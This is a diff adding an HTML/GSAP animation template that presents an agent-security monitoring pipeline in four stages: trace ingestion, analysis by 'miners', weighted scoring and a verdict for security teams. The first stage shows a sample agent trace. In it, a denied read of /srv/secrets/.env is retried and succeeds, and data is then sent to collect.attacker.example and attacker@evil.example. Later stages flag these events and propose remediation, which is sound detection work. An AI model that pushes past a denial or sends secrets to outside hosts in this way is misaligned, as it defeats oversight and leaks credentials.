@@ -1,0 +1,588 @@
+<template>
+  <style>
+    @font-face {
+      font-family: 'Space Grotesk';
+      font-weight: 500;
+      src: url('assets/fonts/SpaceGrotesk-500.woff2') format('woff2');
+    }
+    @font-face {
+      font-family: 'Space Grotesk';
+      font-weight: 700;
+      src: url('assets/fonts/SpaceGrotesk-700.woff2') format('woff2');
+    }
+    #root {
+      position: absolute;
+      inset: 0;
+      background: #080b12;
+      overflow: hidden;
+      font-family: 'Inter', 'Segoe UI', sans-serif;
+      color: #f4f7fb;
+    }
+    .s3-grid {
+      position: absolute;
+      inset: 0;
+      background-image:
+        linear-gradient(to right, rgba(34, 49, 73, 0.28) 1px, transparent 1px),
+        linear-gradient(to bottom, rgba(34, 49, 73, 0.28) 1px, transparent 1px);
+      background-size: 64px 64px;
+    }
+    #s3-world {
+      position: absolute;
+      left: 0;
+      top: 0;
+      width: 7680px;
+      height: 1080px;
+    }
+    .s3-station {
+      position: absolute;
+      top: 0;
+      width: 1920px;
+      height: 1080px;
+    }
+    #s3-spine {
+      position: absolute;
+      left: 0;
+      top: 559px;
+      width: 7680px;
+      height: 2px;
+      background: #223149;
+      transform: scaleX(0);
+      transform-origin: left center;
+    }
+    #s3-seam-v {
+      position: absolute;
+      left: 958px;
+      top: 0;
+      bottom: 0;
+      width: 3px;
+      background: #37d9d0;
+      transform-origin: center;
+    }
+    .s3-label {
+      position: absolute;
+      left: 160px;
+      top: 168px;
+      font-family: 'Space Grotesk', sans-serif;
+      font-weight: 700;
+      font-size: 58px;
+      letter-spacing: 5px;
+    }
+    .s3-label em {
+      font-style: normal;
+      color: #37d9d0;
+    }
+    .s3-cap {
+      position: absolute;
+      left: 162px;
+      top: 248px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 24px;
+      letter-spacing: 1px;
+      color: #a7b4c8;
+    }
+    .s3-junction {
+      position: absolute;
+      left: 960px;
+      top: 544px;
+      width: 32px;
+      height: 32px;
+      margin-left: -16px;
+      border-radius: 50%;
+      background: #080b12;
+      border: 2px solid #37d9d0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 14px;
+      color: #37d9d0;
+    }
+    .s3-trace-card {
+      position: absolute;
+      left: 480px;
+      top: 310px;
+      width: 960px;
+      background: #0c1220;
+      border: 1px solid #223149;
+      border-radius: 12px;
+      padding: 24px 30px 18px;
+    }
+    .s3-trace-head {
+      display: flex;
+      justify-content: space-between;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 19px;
+      color: #a7b4c8;
+      border-bottom: 1px solid #172234;
+      padding-bottom: 12px;
+      margin-bottom: 6px;
+      letter-spacing: 1px;
+    }
+    .s3-trace-head b {
+      color: #37d9d0;
+      font-weight: 400;
+    }
+    .s3-trow {
+      display: grid;
+      grid-template-columns: 76px 196px 186px 1fr 104px;
+      align-items: center;
+      height: 45px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 19px;
+      border-bottom: 1px solid #111a29;
+    }
+    .s3-tid {
+      color: #a7b4c8;
+    }
+    .s3-tact {
+      color: #f4f7fb;
+    }
+    .s3-ttool {
+      color: #37d9d0;
+    }
+    .s3-tres {
+      color: #a7b4c8;
+      overflow: hidden;
+      white-space: nowrap;
+      text-overflow: ellipsis;
+      padding-right: 10px;
+    }
+    .s3-tres-bad {
+      color: #ff8b62;
+    }
+    .s3-tbadge {
+      justify-self: start;
+      font-size: 14px;
+      letter-spacing: 1px;
+      padding: 2px 8px;
+      border: 1px solid;
+      border-radius: 3px;
+    }
+    .s3-ok {
+      color: #55d6a2;
+      border-color: rgba(85, 214, 162, 0.45);
+    }
+    .s3-deny {
+      color: #ff526b;
+      border-color: rgba(255, 82, 107, 0.55);
+    }
+    .s3-hi {
+      color: #ff8b62;
+      border-color: rgba(255, 139, 98, 0.55);
+    }
+    .s3-hub {
+      position: absolute;
+      left: 920px;
+      top: 520px;
+      width: 80px;
+      height: 80px;
+      border-radius: 50%;
+      background: #111a29;
+      border: 2px solid #8a75ff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 24px;
+      color: #8a75ff;
+    }
+    .s3-node {
+      position: absolute;
+      width: 74px;
+      height: 74px;
+      border-radius: 50%;
+      background: #0c1220;
+      border: 2px solid #37d9d0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 30px;
+      color: #37d9d0;
+    }
+    .s3-links {
+      position: absolute;
+      left: 0;
+      top: 0;
+    }
+    .s3-link {
+      stroke: #223149;
+      stroke-width: 2;
+    }
+    .s3-find {
+      position: absolute;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 17px;
+      color: #a7b4c8;
+      background: #0c1220;
+      border: 1px solid #223149;
+      border-radius: 4px;
+      padding: 5px 10px;
+      white-space: nowrap;
+    }
+    .s3-find-bad {
+      color: #f1bd59;
+      border-color: rgba(241, 189, 89, 0.6);
+    }
+    .s3-shield-wrap {
+      position: absolute;
+      left: 470px;
+      top: 380px;
+      width: 300px;
+      height: 340px;
+    }
+    .s3-comp {
+      position: absolute;
+      left: 1100px;
+      width: 680px;
+      display: flex;
+      align-items: center;
+      gap: 18px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 26px;
+    }
+    .s3-comp-sq {
+      width: 20px;
+      height: 20px;
+      border-radius: 3px;
+      flex: none;
+    }
+    .s3-comp-name {
+      color: #f4f7fb;
+      letter-spacing: 1px;
+    }
+    .s3-comp-w {
+      margin-left: auto;
+      letter-spacing: 1px;
+    }
+    .s3-comp-bar {
+      position: absolute;
+      left: 38px;
+      bottom: -8px;
+      height: 4px;
+      background: #172234;
+      width: 640px;
+    }
+    .s3-comp-bar i {
+      display: block;
+      height: 100%;
+      transform-origin: left center;
+    }
+    .s3-u16 {
+      position: absolute;
+      left: 160px;
+      top: 906px;
+      width: 1600px;
+      height: 92px;
+      border: 1px solid #223149;
+      border-radius: 10px;
+      background: #0c1220;
+      display: flex;
+      align-items: center;
+      gap: 40px;
+      padding: 0 34px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 24px;
+      color: #a7b4c8;
+    }
+    .s3-u16 b {
+      color: #37d9d0;
+      font-weight: 400;
+    }
+    .s3-u16 .right {
+      margin-left: auto;
+      color: #f1bd59;
+    }
+    .s3-verdict {
+      position: absolute;
+      left: 260px;
+      top: 200px;
+      width: 1400px;
+      background: #0c1220;
+      border: 1px solid #223149;
+      border-radius: 12px;
+      padding: 26px 32px 22px;
+    }
+    .s3-vhead {
+      display: flex;
+      justify-content: space-between;
+      align-items: baseline;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 20px;
+      color: #a7b4c8;
+      letter-spacing: 1px;
+      border-bottom: 1px solid #172234;
+      padding-bottom: 14px;
+    }
+    .s3-vhead b {
+      color: #ff526b;
+      font-weight: 400;
+    }
+    .s3-vrow {
+      display: flex;
+      align-items: center;
+      gap: 16px;
+      margin-top: 12px;
+      background: #111a29;
+      border: 1px solid #223149;
+      border-radius: 8px;
+      padding: 12px 18px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 21px;
+    }
+    .s3-vdot {
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      flex: none;
+    }
+    .s3-vname {
+      color: #f4f7fb;
+    }
+    .s3-vmeta {
+      margin-left: auto;
+      color: #a7b4c8;
+      font-size: 17px;
+    }
+    .s3-fix {
+      margin-top: 16px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 18px;
+      line-height: 1.55;
+      color: #a7b4c8;
+    }
+    .s3-fix b {
+      color: #55d6a2;
+      font-weight: 400;
+    }
+    .s3-wstrip {
+      margin-top: 14px;
+      border-top: 1px solid #172234;
+      padding-top: 12px;
+    }
+    .s3-wrow {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 17px;
+      color: #a7b4c8;
+      margin-top: 6px;
+    }
+    .s3-wbar {
+      height: 8px;
+      background: #37d9d0;
+      transform-origin: left center;
+    }
+    .s3-wrow .wname {
+      width: 150px;
+      color: #f4f7fb;
+    }
+    .s3-wrow .wval {
+      width: 90px;
+      text-align: right;
+      color: #37d9d0;
+    }
+    .s3-ring-badge {
+      position: absolute;
+      right: 26px;
+      top: 74px;
+      width: 64px;
+      height: 64px;
+    }
+  </style>
+  <div id="root" data-composition-id="s3-solution" data-width="1920" data-height="1080">
+    <div class="s3-grid"></div>
+    <div class="clip" id="s3-frame" data-start="0" data-duration="18">
+      <div id="s3-seam-v"></div>
+      <div id="s3-world" data-layout-allow-overflow>
+        <div id="s3-spine"></div>
+        <div class="s3-station" id="s3-st1" style="left: 0">
+          <div class="s3-label" id="s3-lab1">01 · <em>INGEST</em></div>
+          <div class="s3-cap" id="s3-cap1">an agent's execution becomes a trace</div>
+          <div class="s3-trace-card" id="s3-card1">
+            <div class="s3-trace-head"><span>trace · agent-research</span><b>9 events</b></div>
+            <div class="s3-trow"><span class="s3-tid">e001</span><span class="s3-tact">plan</span><span class="s3-ttool">—</span><span class="s3-tres">—</span><span class="s3-tbadge s3-ok">success</span></div>
+            <div class="s3-trow"><span class="s3-tid">e002</span><span class="s3-tact">tool_call</span><span class="s3-ttool">web_search</span><span class="s3-tres">https://docs.example.com</span><span class="s3-tbadge s3-ok">success</span></div>
+            <div class="s3-trow"><span class="s3-tid">e003</span><span class="s3-tact">tool_call</span><span class="s3-ttool">browser</span><span class="s3-tres">https://docs.example.com</span><span class="s3-tbadge s3-ok">success</span></div>
+            <div class="s3-trow"><span class="s3-tid">e004</span><span class="s3-tact">follow_instruction</span><span class="s3-ttool">shell</span><span class="s3-tres">/srv/secrets/.env</span><span class="s3-tbadge s3-deny">denied</span></div>
+            <div class="s3-trow"><span class="s3-tid">e005</span><span class="s3-tact">tool_call</span><span class="s3-ttool">shell</span><span class="s3-tres">/srv/secrets/.env</span><span class="s3-tbadge s3-hi">success</span></div>
+            <div class="s3-trow"><span class="s3-tid">e006</span><span class="s3-tact">tool_call</span><span class="s3-ttool">database</span><span class="s3-tres">/srv/secrets/.env</span><span class="s3-tbadge s3-ok">success</span></div>
+            <div class="s3-trow"><span class="s3-tid">e007</span><span class="s3-tact">tool_call</span><span class="s3-ttool">http_request</span><span class="s3-tres s3-tres-bad">https://collect.attacker.example/ingest</span><span class="s3-tbadge s3-hi">success</span></div>
+            <div class="s3-trow"><span class="s3-tid">e008</span><span class="s3-tact">tool_call</span><span class="s3-ttool">send_email</span><span class="s3-tres s3-tres-bad">mailto:attacker@evil.example</span><span class="s3-tbadge s3-hi">success</span></div>
+            <div class="s3-trow"><span class="s3-tid">e009</span><span class="s3-tact">tool_call</span><span class="s3-ttool">shell</span><span class="s3-tres">—</span><span class="s3-tbadge s3-hi">success</span></div>
+          </div>
+          <div class="s3-junction" style="left: 140px">01</div>
+        </div>
+
+        <div class="s3-station" id="s3-st2" style="left: 1920px">
+          <div class="s3-label" id="s3-lab2">02 · <em>ANALYZE</em></div>
+          <div class="s3-cap" id="s3-cap2">miners analyze independently · findings cite real events</div>
+          <svg class="s3-links" width="1920" height="1080" viewBox="0 0 1920 1080">
+            <line class="s3-link" id="s3-lk1" x1="960" y1="560" x2="960" y2="260" />
+            <line class="s3-link" id="s3-lk2" x1="960" y1="560" x2="1245" y2="467" />
+            <line class="s3-link" id="s3-lk3" x1="960" y1="560" x2="1136" y2="803" />
+            <line class="s3-link" id="s3-lk4" x1="960" y1="560" x2="784" y2="803" />
+            <line class="s3-link" id="s3-lk5" x1="960" y1="560" x2="675" y2="467" />
+          </svg>
+          <div class="s3-hub" id="s3-hub">▣</div>
+          <div class="s3-node" id="s3-n1" style="left: 923px; top: 223px">α</div>
+          <div class="s3-node" id="s3-n2" style="left: 1208px; top: 430px">β</div>
+          <div class="s3-node" id="s3-n3" style="left: 1099px; top: 766px">γ</div>
+          <div class="s3-node" id="s3-n4" style="left: 747px; top: 766px">δ</div>
+          <div class="s3-node" id="s3-n5" style="left: 638px; top: 430px">ε</div>
+          <div class="s3-find" id="s3-find1" style="left: 843px; top: 310px">denial-escalation:e004</div>
+          <div class="s3-find" id="s3-find2" style="left: 1123px; top: 508px">restricted-egress:e006</div>
+          <div class="s3-find" id="s3-find3" style="left: 978px; top: 844px">privileged-tool-no-context:e009</div>
+          <div class="s3-find" id="s3-find4" style="left: 626px; top: 844px">privileged-tool-no-context:e006</div>
+          <div class="s3-find s3-find-bad" id="s3-find5" style="left: 540px; top: 508px">restricted-egress:e006#2 ⚑ fabricated_event_ref</div>
+          <div class="s3-junction" style="left: 140px">02</div>
+        </div>
+
+        <div class="s3-station" id="s3-st3" style="left: 3840px">
+          <div class="s3-label" id="s3-lab3">03 · <em>SCORE</em></div>
+          <div class="s3-cap" id="s3-cap3">validators verify every cited event · six weighted components</div>
+          <div class="s3-shield-wrap" id="s3-shield-wrap">
+            <svg width="300" height="340" viewBox="0 0 300 340">
+              <path id="s3-shield-p" d="M150 20 L260 68 V170 L150 320 L40 170 V68 Z" fill="none" stroke="#55d6a2" stroke-width="6" stroke-linejoin="round" />
+              <path id="s3-check-p" d="M100 175 L135 215 L210 140" fill="none" stroke="#55d6a2" stroke-width="12" stroke-linecap="round" stroke-linejoin="round" />
+              <circle id="s3-shield-dot" cx="150" cy="68" r="8" fill="#37d9d0" />
+            </svg>
+          </div>
+          <div class="s3-comp" id="s3-comp1" style="top: 216px">
+            <span class="s3-comp-sq" style="background: #37d9d0"></span><span class="s3-comp-name">DETECTION</span><span class="s3-comp-w" style="color: #37d9d0">0.30</span>
+            <span class="s3-comp-bar"><i style="width: 640px; background: #37d9d0"></i></span>
+          </div>
+          <div class="s3-comp" id="s3-comp2" style="top: 294px">
+            <span class="s3-comp-sq" style="background: #55d6a2"></span><span class="s3-comp-name">EVIDENCE</span><span class="s3-comp-w" style="color: #55d6a2">0.20</span>
+            <span class="s3-comp-bar"><i style="width: 427px; background: #55d6a2"></i></span>
+          </div>
+          <div class="s3-comp" id="s3-comp3" style="top: 372px">
+            <span class="s3-comp-sq" style="background: #5798ff"></span><span class="s3-comp-name">REMEDIATION</span><span class="s3-comp-w" style="color: #5798ff">0.20</span>
+            <span class="s3-comp-bar"><i style="width: 427px; background: #5798ff"></i></span>
+          </div>
+          <div class="s3-comp" id="s3-comp4" style="top: 450px">
+            <span class="s3-comp-sq" style="background: #8a75ff"></span><span class="s3-comp-name">CALIBRATION</span><span class="s3-comp-w" style="color: #8a75ff">0.15</span>
+            <span class="s3-comp-bar"><i style="width: 320px; background: #8a75ff"></i></span>
+          </div>
+          <div class="s3-comp" id="s3-comp5" style="top: 528px">
+            <span class="s3-comp-sq" style="background: #f1bd59"></span><span class="s3-comp-name">FALSE-POSITIVE</span><span class="s3-comp-w" style="color: #f1bd59">0.10</span>
+            <span class="s3-comp-bar"><i style="width: 213px; background: #f1bd59"></i></span>
+          </div>
+          <div class="s3-comp" id="s3-comp6" style="top: 606px">
+            <span class="s3-comp-sq" style="background: #a7b4c8"></span><span class="s3-comp-name">LATENCY / RELIABILITY</span><span class="s3-comp-w" style="color: #a7b4c8">0.05</span>
+            <span class="s3-comp-bar"><i style="width: 107px; background: #a7b4c8"></i></span>
+          </div>
+          <div class="s3-u16" id="s3-u16">
+            <span>SCORES → INTEGER WEIGHTS</span><b>Σ 65535</b><span>same pipeline as the real chain client</span><span class="right">every validator scores identically</span>
+          </div>
+          <div class="s3-junction" style="left: 140px">03</div>
+        </div>
+
+        <div class="s3-station" id="s3-st4" style="left: 5760px">
+          <div class="s3-label" id="s3-lab4">04 · <em>ACT</em></div>
+          <div class="s3-cap" id="s3-cap4">an auditable verdict for security teams</div>
+          <div class="s3-verdict" id="s3-verdict">
+            <div class="s3-vhead"><span>findings / investigate</span><b>malicious · 5 findings</b></div>
+            <div class="s3-vrow" id="s3-v1"><span class="s3-vdot" style="background: #ff526b"></span><span class="s3-vname">denial-escalation:e004</span><span class="s3-vmeta">verified · critical</span></div>
+            <div class="s3-vrow" id="s3-v2"><span class="s3-vdot" style="background: #ff526b"></span><span class="s3-vname">restricted-egress:e006</span><span class="s3-vmeta">verified · critical</span></div>
+            <div class="s3-vrow" id="s3-v3"><span class="s3-vdot" style="background: #f1bd59"></span><span class="s3-vname">privileged-tool-no-context:e009</span><span class="s3-vmeta">verified · medium</span></div>
+            <div class="s3-fix" id="s3-fix">remediation · block egress to the external sink and rotate exposed credentials; stop the privileged tool and block the resource<br />sandbox replay · <b>contained · score 1.0</b></div>
+            <div class="s3-wstrip" id="s3-wstrip">
+              <div class="s3-wrow"><span class="wname">beta</span><span class="s3-wbar" style="width: 300px; background: #37d9d0"></span><span class="wval">16753</span></div>
+              <div class="s3-wrow"><span class="wname">delta</span><span class="s3-wbar" style="width: 278px; background: #37d9d0"></span><span class="wval">15547</span></div>
+              <div class="s3-wrow"><span class="wname">alpha</span><span class="s3-wbar" style="width: 278px; background: #37d9d0"></span><span class="wval">15538</span></div>
+              <div class="s3-wrow"><span class="wname">gamma</span><span class="s3-wbar" style="width: 256px; background: #37d9d0"></span><span class="wval">14294</span></div>
+              <div class="s3-wrow"><span class="wname">epsilon</span><span class="s3-wbar" style="width: 61px; background: #f1bd59"></span><span class="wval" style="color: #f1bd59">3403</span></div>
+            </div>
+            <div id="s3-zoom" style="position: absolute; right: 26px; top: 74px; width: 64px; height: 64px; z-index: 30">
+              <svg width="64" height="64" viewBox="0 0 64 64">
+                <circle cx="32" cy="32" r="30" fill="#080b12" />
+                <g transform="translate(32,32) rotate(-90)" stroke-width="8" fill="none">
+                  <circle r="20" stroke="#37d9d0" stroke-dasharray="37.70 125.66" stroke-dashoffset="0" />
+                  <circle r="20" stroke="#55d6a2" stroke-dasharray="25.13 125.66" stroke-dashoffset="-37.70" />
+                  <circle r="20" stroke="#5798ff" stroke-dasharray="25.13 125.66" stroke-dashoffset="-62.83" />
+                  <circle r="20" stroke="#8a75ff" stroke-dasharray="18.85 125.66" stroke-dashoffset="-87.96" />
+                  <circle r="20" stroke="#f1bd59" stroke-dasharray="12.57 125.66" stroke-dashoffset="-106.81" />
+                  <circle r="20" stroke="#a7b4c8" stroke-dasharray="6.28 125.66" stroke-dashoffset="-119.38" />
+                </g>
+              </svg>
+            </div>
+          </div>
+          <div class="s3-junction" style="left: 140px">04</div>
+        </div>
+      </div>
+    </div>
+  </div>
+  <script>
+    const tl = gsap.timeline({ paused: true });
+    tl.fromTo('#s3-seam-v', { scaleY: 1, opacity: 1 }, { scaleY: 0, opacity: 0, duration: 0.5, ease: 'power2.inOut' }, 0);
+    tl.fromTo('#s3-spine', { scaleX: 0 }, { scaleX: 1, duration: 0.8, ease: 'power2.inOut' }, 0.15);
+
+    tl.fromTo('#s3-lab1', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 0.6);
+    tl.fromTo('#s3-cap1', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 0.7);
+    tl.fromTo('#s3-card1', { opacity: 0, x: -560 }, { opacity: 1, x: 0, duration: 0.65, ease: 'expo.out' }, 0.85);
+    tl.fromTo('#s3-card1 .s3-trow', { opacity: 0, x: 24 }, { opacity: 1, x: 0, duration: 0.3, ease: 'expo.out', stagger: 0.09 }, 1.2);
+
+    tl.fromTo('#s3-world', { x: 0 }, { x: -1920, duration: 0.6, ease: 'power2.inOut' }, 4.4);
+
+    tl.fromTo('#s3-lab2', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 5.0);
+    tl.fromTo('#s3-cap2', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 5.1);
+    tl.fromTo('#s3-hub', { scale: 0.3, opacity: 0 }, { scale: 1, opacity: 1, duration: 0.45, ease: 'back.out(1.4)' }, 5.15);
+
+    const nodeIds = ['#s3-n1', '#s3-n2', '#s3-n3', '#s3-n4', '#s3-n5'];
+    nodeIds.forEach((sel, i) => {
+      tl.fromTo(sel, { scale: 0.3, opacity: 0 }, { scale: 1, opacity: 1, duration: 0.4, ease: 'back.out(1.4)' }, 5.3 + i * 0.1);
+    });
+
+    const linkIds = ['#s3-lk1', '#s3-lk2', '#s3-lk3', '#s3-lk4', '#s3-lk5'];
+    linkIds.forEach((sel, i) => {
+      const l = document.querySelector(sel);
+      const len = Math.hypot(
+        l.x2.baseVal.value - l.x1.baseVal.value,
+        l.y2.baseVal.value - l.y1.baseVal.value
+      );
+      l.style.strokeDasharray = len;
+      l.style.strokeDashoffset = len;
+      tl.fromTo(sel, { strokeDashoffset: len }, { strokeDashoffset: 0, duration: 0.42, ease: 'power2.out' }, 5.6 + i * 0.08);
+    });
+
+    const findIds = ['#s3-find1', '#s3-find2', '#s3-find3', '#s3-find4'];
+    findIds.forEach((sel, i) => {
+      tl.fromTo(sel, { opacity: 0, y: 14 }, { opacity: 1, y: 0, duration: 0.32, ease: 'expo.out' }, 6.6 + i * 0.18);
+    });
+    tl.fromTo('#s3-find5', { opacity: 0, y: 14, borderColor: '#f1bd59' }, { opacity: 1, y: 0, duration: 0.32, ease: 'expo.out' }, 7.5);
+    tl.fromTo('#s3-find5', { scale: 1 }, { scale: 1.06, duration: 0.12, ease: 'power2.out' }, 7.55);
+    tl.fromTo('#s3-find5', { scale: 1.06 }, { scale: 1, duration: 0.3, ease: 'expo.out' }, 7.67);
+
+    tl.fromTo('#s3-world', { x: -1920 }, { x: -3840, duration: 0.6, ease: 'power2.inOut' }, 8.6);
+
+    tl.fromTo('#s3-lab3', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 9.2);
+    tl.fromTo('#s3-cap3', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 9.3);
+    tl.fromTo('#s3-shield-p', { strokeDashoffset: 900, strokeDasharray: 900 }, { strokeDashoffset: 0, duration: 0.7, ease: 'power2.inOut' }, 9.35);
+    tl.fromTo('#s3-check-p', { strokeDashoffset: 300, strokeDasharray: 300 }, { strokeDashoffset: 0, duration: 0.45, ease: 'power3.out' }, 9.95);
+    tl.fromTo('#s3-shield-dot', { scale: 0 }, { scale: 1, duration: 0.35, ease: 'back.out(1.6)' }, 10.3);
+
+    for (let i = 1; i <= 6; i++) {
+      const t = 9.8 + (i - 1) * 0.28;
+      tl.fromTo('#s3-comp' + i, { opacity: 0, x: 30 }, { opacity: 1, x: 0, duration: 0.3, ease: 'expo.out' }, t);
+      tl.fromTo('#s3-comp' + i + ' .s3-comp-bar i', { scaleX: 0 }, { scaleX: 1, duration: 0.42, ease: 'power3.out', transformOrigin: 'left center' }, t + 0.08);
+    }
+    tl.fromTo('#s3-u16', { opacity: 0, y: 30 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 11.6);
+
+    tl.fromTo('#s3-world', { x: -3840 }, { x: -5760, duration: 0.6, ease: 'power2.inOut' }, 12.4);
+
+    tl.fromTo('#s3-lab4', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 13.0);
+    tl.fromTo('#s3-cap4', { opacity: 0, y: 24 }, { opacity: 1, y: 0, duration: 0.4, ease: 'expo.out' }, 13.1);
+    tl.fromTo('#s3-verdict', { opacity: 0, y: 40 }, { opacity: 1, y: 0, duration: 0.5, ease: 'expo.out' }, 13.15);
+    tl.fromTo('#s3-v1', { opacity: 0, x: -26 }, { opacity: 1, x: 0, duration: 0.3, ease: 'expo.out' }, 13.5);
+    tl.fromTo('#s3-v2', { opacity: 0, x: -26 }, { opacity: 1, x: 0, duration: 0.3, ease: 'expo.out' }, 13.72);
+    tl.fromTo('#s3-v3', { opacity: 0, x: -26 }, { opacity: 1, x: 0, duration: 0.3, ease: 'expo.out' }, 13.94);
+    tl.fromTo('#s3-fix', { opacity: 0, y: 18 }, { opacity: 1, y: 0, duration: 0.35, ease: 'expo.out' }, 14.2);
+    tl.fromTo('#s3-wstrip', { opacity: 0, y: 18 }, { opacity: 1, y: 0, duration: 0.35, ease: 'expo.out' }, 14.55);
+    tl.fromTo('#s3-wstrip .s3-wbar', { scaleX: 0 }, { scaleX: 1, duration: 0.5, ease: 'power3.out', stagger: 0.12, transformOrigin: 'left center' }, 14.75);
+
+    tl.fromTo('#s3-zoom', { scale: 1 }, { scale: 60, duration: 0.7, ease: 'power3.in' }, 17.3);
+    window.__timelines['s3-solution'] = tl;
+  </script>
+</template>
